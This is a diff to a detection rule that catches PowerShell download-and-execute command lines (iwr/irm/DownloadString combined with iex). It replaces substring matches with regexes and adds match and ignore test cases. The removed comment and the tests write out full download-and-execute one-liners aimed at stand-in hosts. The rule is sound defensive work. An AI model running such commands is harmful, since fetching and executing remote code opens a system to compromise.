@@ -20,9 +20,7 @@ detection:
             - '.DownloadString('
             - '.DownloadFile('
             - 'Invoke-WebRequest '
-            - 'iwr '
             - 'Invoke-RestMethod '
-            - 'irm '  # powershell -ep bypass -w h -c irm test.domain/ffe | iex
     selection_iex:
         CommandLine|contains:
             - ';iex $'
@@ -31,12 +29,25 @@ detection:
             - 'I`E`X'
             - 'I`EX'
             - 'IE`X'
-            - 'iex '
             - 'IEX ('
             - 'IEX('
             - 'Invoke-Expression'
-    condition: all of selection_*
+    short_download:
+        CommandLine|re|i: '(?:^|[^\w.-])(?:iwr|irm)\s'
+    short_iex:
+        CommandLine|re|i: '(?:^|[^\w.-])iex\s'
+    condition: (selection_download or short_download) and (selection_iex or short_iex)
 falsepositives:
     - Some PowerShell installers were seen using similar combinations. Apply filters accordingly
 level: high
 regression_tests_path: regression_data/rules/windows/process_creation/proc_creation_win_powershell_download_iex/info.yml
+changed:
+  why: '''irm '' is also the end of ''Confirm '', and ''iex '' of longer words.'
+  was: 'd4203252c45e5d30'
+tests:
+  match:
+    - CommandLine: powershell -c "iex (irm http://10.0.0.5/a)"
+    - CommandLine: powershell IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/a')
+    - CommandLine: powershell -c "iwr http://10.0.0.5/a|iex "
+  ignore:
+    - CommandLine: powershell -c "Remove-Item x -Confirm ; Invoke-Expression $y"
